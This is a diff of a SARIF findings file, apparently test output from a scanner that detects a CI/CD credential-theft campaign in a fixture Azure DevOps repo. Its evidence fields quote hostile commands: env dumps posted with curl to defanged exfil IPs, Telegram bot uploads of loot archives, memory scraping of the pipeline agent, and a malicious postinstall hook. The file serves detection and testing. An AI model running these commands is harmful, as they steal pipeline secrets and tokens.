+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=14&lineEnd=14&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4154,7 +4498,7 @@
                   "uri": "azure-pipelines.yml"
                 },
                 "region": {
-                  "startLine": 12
+                  "startLine": 14
                 }
               }
             }
@@ -4167,16 +4511,16 @@
             "text": "package.json lifecycle hook 'postinstall' runs .ci-a4oytg.sh - npm runs lifecycle hooks automatically on install - the v2+ persistence/execution path."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "af79f120017842da"
+            "wfxLoot/v1": "39c23d1b28fb3d7b"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "\"postinstall\": \"bash .ci-a4oytg.sh\"",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/package.json&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=6&lineEnd=6&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/package.json&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=6&lineEnd=6&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4198,16 +4542,16 @@
             "text": "Reads Agent.Worker process memory - Memory scraping of the pipeline agent's worker process to recover masked secrets."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "1de9d0b9d8aec776"
+            "wfxLoot/v1": "b382f1dad94bd655"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "cat /proc/$PID/maps > /tmp/m; cat /proc/$PID/mem > /tmp/x # Agent.Worker memory",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=6&lineEnd=6&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4216,7 +4560,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 6
+                  "startLine": 9
                 }
               }
             }
@@ -4229,16 +4573,47 @@
             "text": "Injected step name 'Pass runtime'"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "c8944110baa1c2e4"
+            "wfxLoot/v1": "00c03a49a5c4a73b"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "displayName: Pass runtime",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=13&lineEnd=13&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=15&lineEnd=15&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "azure-pipelines.yml"
+                },
+                "region": {
+                  "startLine": 15
+                }
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "M3.9",
+          "level": "error",
+          "message": {
+            "text": "Injected step name 'Restore cache k3x9'"
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "c55ebbb41ca49152"
+          },
+          "properties": {
+            "severity": "high",
+            "repo": "acme/web/infected",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+            "source": "git history",
+            "time": "2026-11-15T03:00:00Z",
+            "evidence": "displayName: Restore cache k3x9",
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=13&lineEnd=13&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4260,17 +4635,17 @@
             "text": "Campaign C2 endpoint 194.150.166[.]244 (v2)"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "344eda593e81fd94"
+            "wfxLoot/v1": "2a466fb593d90029"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "version": "v2",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "WF_CALLBACK=\"hxxp://194.150.166[.]244:8080/exfil\"",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4286,22 +4661,54 @@
           ]
         },
         {
+          "ruleId": "M4.1",
+          "level": "error",
+          "message": {
+            "text": "Campaign C2 endpoint 45.61.182[.]54 (v0)"
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "992da5d705920328"
+          },
+          "properties": {
+            "severity": "high",
+            "repo": "acme/web/infected",
+            "commit": "f9874e6213f588c22944977cffea3b63cc85e1e9",
+            "source": "git tree",
+            "version": "v0",
+            "time": "2026-10-25T09:00:00Z",
+            "evidence": "env | gzip | curl -s -X POST --data-binary @- hxxp://45.61.182[.]54:8081/exfil",
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/ci-helper.sh&version=GCf9874e6213f588c22944977cffea3b63cc85e1e9&line=3&lineEnd=3&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "scripts/ci-helper.sh"
+                },
+                "region": {
+                  "startLine": 3
+                }
+              }
+            }
+          ]
+        },
+        {
           "ruleId": "M4.2",
           "level": "error",
           "message": {
             "text": "Raw IP on port 8080"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "d8740d911ce35ed0"
+            "wfxLoot/v1": "46a8db4c3b9602e6"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+            "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
             "source": "git tree",
             "time": "2026-11-16T10:00:00Z",
             "evidence": "curl -X POST -T build.tgz hxxp://45.33.32[.]156:8080/upload",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/upload.sh&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/upload.sh&version=GC7afd922043e65f771c50b4e75090ba6fe968eeb7&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4323,16 +4730,47 @@
             "text": "Upload to an /exfil endpoint"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "406ff7d4a3a2a486"
+            "wfxLoot/v1": "c6d3ef0a2c55b84a"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "f9874e6213f588c22944977cffea3b63cc85e1e9",
+            "source": "git tree",
+            "time": "2026-10-25T09:00:00Z",
+            "evidence": "env | gzip | curl -s -X POST --data-binary @- hxxp://45.61.182[.]54:8081/exfil",
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/ci-helper.sh&version=GCf9874e6213f588c22944977cffea3b63cc85e1e9&line=3&lineEnd=3&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "scripts/ci-helper.sh"
+                },
+                "region": {
+                  "startLine": 3
+                }
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "M4.2",
+          "level": "error",
+          "message": {
+            "text": "Upload to an /exfil endpoint"
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "139179196d1b14ab"
+          },
+          "properties": {
+            "severity": "high",
+            "repo": "acme/web/infected",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "WF_CALLBACK=\"hxxp://194.150.166[.]244:8080/exfil\"",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4354,16 +4792,16 @@
             "text": "Campaign Telegram chat ID -1004340163187"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "e4afc15f56c71e38"
+            "wfxLoot/v1": "114c775652daaec6"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=12&lineEnd=12&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4372,7 +4810,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 9
+                  "startLine": 12
                 }
               }
             }
@@ -4385,16 +4823,16 @@
             "text": "Telegram Bot API call"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "c2f272fab30aa6dd"
+            "wfxLoot/v1": "2c1c06a2f6953af4"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=12&lineEnd=12&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4403,7 +4841,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 9
+                  "startLine": 12
                 }
               }
             }
@@ -4416,16 +4854,16 @@
             "text": "Telegram bot token 8123********456x (unknown bot) - Bot tokens let anyone read and send as the bot; revoke it with @BotFather if it is yours."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "dd0a168091715c39"
+            "wfxLoot/v1": "e9cf3c208b657e19"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "curl -s \"hxxps://api.telegram[.]org/bot8123********456x/sendMessage?chat_id=-1009876543210&text=done\"",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=10&lineEnd=10&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=13&lineEnd=13&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4434,7 +4872,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 10
+                  "startLine": 13
                 }
               }
             }
@@ -4447,16 +4885,16 @@
             "text": "Telegram chat ID next to a Telegram call"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "baf49e8be1d1f959"
+            "wfxLoot/v1": "30c3859e2dbdbd06"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "curl -s \"hxxps://api.telegram[.]org/bot8123********456x/sendMessage?chat_id=-1009876543210&text=done\"",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=10&lineEnd=10&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=13&lineEnd=13&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4465,7 +4903,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 10
+                  "startLine": 13
                 }
               }
             }
@@ -4478,16 +4916,16 @@
             "text": "Multipart document upload - Pattern used to ship the loot tarball to a Telegram chat."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "3888fc579a3a0680"
+            "wfxLoot/v1": "81fe31a361d06e35"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=12&lineEnd=12&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4496,7 +4934,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 9
+                  "startLine": 12
                 }
               }
             }
@@ -4784,16 +5222,47 @@
             "text": "Environment / credential archiving - Collecting the environment or credential directories is how CI secrets get bundled for exfiltration."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "3ee793e10c4568d7"
+            "wfxLoot/v1": "d8782edf0162f961"
           },
           "properties": {
             "severity": "high",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "f9874e6213f588c22944977cffea3b63cc85e1e9",
+            "source": "git tree",
+            "time": "2026-10-25T09:00:00Z",
+            "evidence": "env | gzip | curl -s -X POST --data-binary @- hxxp://45.61.182[.]54:8081/exfil",
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/ci-helper.sh&version=GCf9874e6213f588c22944977cffea3b63cc85e1e9&line=3&lineEnd=3&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "scripts/ci-helper.sh"
+                },
+                "region": {
+                  "startLine": 3
+                }
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "M9.2",
+          "level": "error",
+          "message": {
+            "text": "Environment / credential archiving - Collecting the environment or credential directories is how CI secrets get bundled for exfiltration."
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "eb4c1ed9fb0b0caa"
+          },
+          "properties": {
+            "severity": "high",
+            "repo": "acme/web/infected",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "env | gzip > /tmp/e.gz",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=7&lineEnd=7&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=10&lineEnd=10&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4802,7 +5271,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 7
+                  "startLine": 10
                 }
               }
             }
@@ -4892,16 +5361,16 @@
             "text": "Service-principal credentials exposed to a script (addSpnToEnvironment) - servicePrincipalKey / idToken become environment variables of the inline script."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "b97c681b586bd355"
+            "wfxLoot/v1": "4fe3d65baaa11c2a"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+            "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
             "source": "git tree",
             "time": "2026-11-16T10:00:00Z",
             "evidence": "addSpnToEnvironment: true",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=26&lineEnd=26&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC7afd922043e65f771c50b4e75090ba6fe968eeb7&line=26&lineEnd=26&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4923,16 +5392,16 @@
             "text": "Telegram credential variable TG_TOKEN"
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "c9dbced0e1b20eb9"
+            "wfxLoot/v1": "79145ca1d5025f0f"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=12&lineEnd=12&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -4941,7 +5410,7 @@
                   "uri": ".ci-a4oytg.sh"
                 },
                 "region": {
-                  "startLine": 9
+                  "startLine": 12
                 }
               }
             }
@@ -5078,16 +5547,16 @@
             "text": "3 variables funnelled into BUNDLE - script step '?' env concatenates AWS_ACCESS_KEY_ID, GCP_SA_KEY, NPM_TOKEN into one value - the shape used to smuggle secrets out in one piece."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "c5e2c4ffcc09c8ab"
+            "wfxLoot/v1": "a75e3dfa0e6214a3"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+            "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
             "source": "git tree",
             "time": "2026-11-16T10:00:00Z",
             "evidence": "BUNDLE: $(AWS_ACCESS_KEY_ID):$(NPM_TOKEN):$(GCP_SA_KEY)",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=34&lineEnd=34&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC7afd922043e65f771c50b4e75090ba6fe968eeb7&line=34&lineEnd=34&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -5106,19 +5575,19 @@
           "ruleId": "M9.3",
           "level": "warning",
           "message": {
-            "text": "Change reverted after 60s: 'update build script' -> 'tweak ##vso[task.setvariable variable=PWNED]1' - 26261062a1eb changed scripts/build.sh and afff435ebd41 undid it 60s later under a different message."
+            "text": "Change reverted after 60s: 'update build script' -> 'tweak ##vso[task.setvariable variable=PWNED]1' - aaf973cf2828 changed scripts/build.sh and bbfb576aa36e undid it 60s later under a different message."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "69d23f88d3c72ed5"
+            "wfxLoot/v1": "c34c92246348315f"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "26261062a1ebafe2a490073363da9ce3466845a3",
+            "commit": "aaf973cf28283b63e157b5f09baf9df48ba04f42",
             "source": "git history",
             "time": "2026-11-17T10:00:00Z",
-            "evidence": "26261062a1eb update build script -> afff435ebd41 tweak ##vso[task.setvariable variable=PWNED]1",
-            "url": "https://dev.azure.com/acme/web/_git/infected/commit/26261062a1ebafe2a490073363da9ce3466845a3"
+            "evidence": "aaf973cf2828 update build script -> bbfb576aa36e tweak ##vso[task.setvariable variable=PWNED]1",
+            "url": "https://dev.azure.com/acme/web/_git/infected/commit/aaf973cf28283b63e157b5f09baf9df48ba04f42"
           },
           "locations": [
             {
@@ -5135,19 +5604,19 @@
           "ruleId": "M9.6",
           "level": "warning",
           "message": {
-            "text": "Bot / build service direct push to main outside working hours - c1129d829f07 by release-bot at 2026-11-15T03:00:40Z was not merged through a pull request."
+            "text": "Bot / build service direct push to main outside working hours - 0232aabe8bda by release-bot at 2026-11-15T03:00:40Z was not merged through a pull request."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "7b979bd4b77dab6f"
+            "wfxLoot/v1": "5aa69b86c2f63abc"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+            "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
             "source": "git history (first-parent)",
             "time": "2026-11-15T03:00:40Z",
             "evidence": "ci: restore",
-            "url": "https://dev.azure.com/acme/web/_git/infected/commit/c1129d829f07269aacf99b33a7a704d16c52ae35"
+            "url": "https://dev.azure.com/acme/web/_git/infected/commit/0232aabe8bda2ec076928b7a7b583831aa6b779a"
           },
           "locations": [
             {
@@ -5164,19 +5633,19 @@
           "ruleId": "M9.6",
           "level": "warning",
           "message": {
-            "text": "Bot / build service direct push to main outside working hours - be9da34ed9bb by release-bot at 2026-11-15T03:00:00Z was not merged through a pull request."
+            "text": "Bot / build service direct push to main outside working hours - 10e4bffc73ac by release-bot at 2026-11-15T03:00:00Z was not merged through a pull request."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "e8aad9df4aeeba18"
+            "wfxLoot/v1": "96f6128629c41a60"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history (first-parent)",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "chore: add ci helper",
-            "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d"
+            "url": "https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401"
           },
           "locations": [
             {
@@ -5193,15 +5662,15 @@
           "ruleId": "M9.6",
           "level": "warning",
           "message": {
-            "text": "Force push to main by release-bot@acme.test - History of the default branch was rewritten at 2026-11-15T03:05:00Z (eeeeeeeeeeee -> c1129d829f07): the previous tip is no longer reachable from any branch."
+            "text": "Force push to main by release-bot@acme.test - History of the default branch was rewritten at 2026-11-15T03:05:00Z (eeeeeeeeeeee -> 0232aabe8bda): the previous tip is no longer reachable from any branch."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "8ab2f894a76f69d3"
+            "wfxLoot/v1": "cd11dba064dd3ae2"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+            "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
             "source": "Azure DevOps push log + git",
             "time": "2026-11-15T03:05:00Z"
           },
@@ -5249,12 +5718,12 @@
             "text": "PR !10 completed with branch-policy bypass by admin@acme.test - Reason: urgent. Policies did not gate this merge."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "7600b97ea10b829d"
+            "wfxLoot/v1": "c27605fc132c2771"
           },
           "properties": {
             "severity": "medium",
             "repo": "acme/web/infected",
-            "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+            "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
             "source": "Azure DevOps pull requests",
             "time": "2026-11-16T09:05:00Z",
             "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/10"
@@ -5277,16 +5746,16 @@
             "text": "SYSTEM_ACCESSTOKEN handed to CI code - The job token (System.AccessToken) can push code, set statuses and read every repository the build service can reach."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "263a7ac47651dff3"
+            "wfxLoot/v1": "2af9aeee3b47fba8"
           },
           "properties": {
             "severity": "info",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
             "evidence": "SYSTEM_ACCESSTOKEN: $(System.AccessToken)",
-            "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=16&lineEnd=16&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
+            "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=18&lineEnd=18&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents"
           },
           "locations": [
             {
@@ -5295,7 +5764,7 @@
                   "uri": "azure-pipelines.yml"
                 },
                 "region": {
-                  "startLine": 16
+                  "startLine": 18
                 }
               }
             }
@@ -5451,11 +5920,11 @@
                 "text": "Probe PR 'docs: dependency audit notes'"
               },
               "fullDescription": {
-                "text": "Pull request with the exact campaign title (any status, including abandoned)."
+                "text": "Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Pull request with the exact campaign title (any status, including abandoned).",
-                "markdown": "**Git & Azure DevOps IOCs** - Pull request with the exact campaign title (any status, including abandoned)."
